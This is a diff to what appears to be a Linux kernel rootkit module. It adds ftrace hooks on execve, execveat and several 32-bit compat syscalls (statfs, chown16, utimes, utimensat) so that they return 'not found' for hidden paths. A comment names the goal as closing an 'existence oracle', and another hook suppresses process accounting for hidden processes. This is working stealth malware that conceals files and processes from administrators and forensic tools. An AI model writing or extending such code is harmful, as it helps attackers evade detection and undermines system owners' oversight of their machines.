@@ -482,14 +482,21 @@ static notrace void execve_precheck_filename(const char __user *filename)
 
 static notrace asmlinkage long hook_execve(const struct pt_regs *regs)
 {
-    execve_precheck_filename((const char __user *)regs->di);
+    const char __user *p = (const char __user *)regs->di;
+    /* A successful exec of a hidden path is a direct existence oracle. */
+    if (should_hide_path(p))
+        return -ENOENT;
+    execve_precheck_filename(p);
     return orig_execve(regs);
 }
 
 static notrace asmlinkage long hook_execveat(const struct pt_regs *regs)
 {
     /* execveat(dirfd, pathname, ...) — pathname in si */
-    execve_precheck_filename((const char __user *)regs->si);
+    const char __user *p = (const char __user *)regs->si;
+    if (should_hide_path_at((int)regs->di, p))
+        return -ENOENT;
+    execve_precheck_filename(p);
     return orig_execveat(regs);
 }
 /* hook_acct_process — suppress process accounting records for hidden processes.
@@ -557,6 +564,77 @@ static asmlinkage long (*orig_futimesat32)(const struct pt_regs *);
 static asmlinkage long (*orig_name_to_handle_at32)(const struct pt_regs *);
 
 
+static asmlinkage long (*orig_compat_sys_statfs32)(const struct pt_regs *);
+static asmlinkage long (*orig_compat_sys_statfs6432)(const struct pt_regs *);
+static asmlinkage long (*orig_lchown1632)(const struct pt_regs *);
+static asmlinkage long (*orig_chown1632)(const struct pt_regs *);
+static asmlinkage long (*orig_utimes_time3232)(const struct pt_regs *);
+static asmlinkage long (*orig_futimesat_time3232)(const struct pt_regs *);
+static asmlinkage long (*orig_utimensat_time3232)(const struct pt_regs *);
+static asmlinkage long (*orig_utimensat_full32)(const struct pt_regs *);
+
+static notrace asmlinkage long hook_compat_sys_statfs32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_compat_sys_statfs32(regs);
+}
+
+
+static notrace asmlinkage long hook_compat_sys_statfs6432(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_compat_sys_statfs6432(regs);
+}
+
+
+static notrace asmlinkage long hook_lchown1632(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_lchown1632(regs);
+}
+
+
+static notrace asmlinkage long hook_chown1632(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_chown1632(regs);
+}
+
+
+static notrace asmlinkage long hook_utimes_time3232(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_utimes_time3232(regs);
+}
+
+
+static notrace asmlinkage long hook_futimesat_time3232(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_futimesat_time3232(regs);
+}
+
+
+static notrace asmlinkage long hook_utimensat_time3232(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_utimensat_time3232(regs);
+}
+
+
+static notrace asmlinkage long hook_utimensat_full32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_utimensat_full32(regs);
+}
 static notrace asmlinkage long hook_link32(const struct pt_regs *regs)
 {
     if (nch_path_blocked((const char __user *)regs->bx) || nch_path_blocked((const char __user *)regs->cx))
@@ -800,6 +878,14 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_utimensat", hook_utimensat32, &orig_utimensat32),
     HOOK("__ia32_sys_utimes", hook_utimes32, &orig_utimes32),
     HOOK("__ia32_sys_futimesat", hook_futimesat32, &orig_futimesat32),
+    HOOK("__ia32_compat_sys_statfs", hook_compat_sys_statfs32, &orig_compat_sys_statfs32),
+    HOOK("__ia32_compat_sys_statfs64", hook_compat_sys_statfs6432, &orig_compat_sys_statfs6432),
+    HOOK("__ia32_sys_lchown16", hook_lchown1632, &orig_lchown1632),
+    HOOK("__ia32_sys_chown16", hook_chown1632, &orig_chown1632),
+    HOOK("__ia32_sys_utimes_time32", hook_utimes_time3232, &orig_utimes_time3232),
+    HOOK("__ia32_sys_futimesat_time32", hook_futimesat_time3232, &orig_futimesat_time3232),
+    HOOK("__ia32_sys_utimensat_time32", hook_utimensat_time3232, &orig_utimensat_time3232),
+    HOOK("__ia32_sys_utimensat", hook_utimensat_full32, &orig_utimensat_full32),
     HOOK("__ia32_sys_name_to_handle_at", hook_name_to_handle_at32, &orig_name_to_handle_at32),
     HOOK("acct_process",          hook_acct_process, &orig_acct_process),
 };
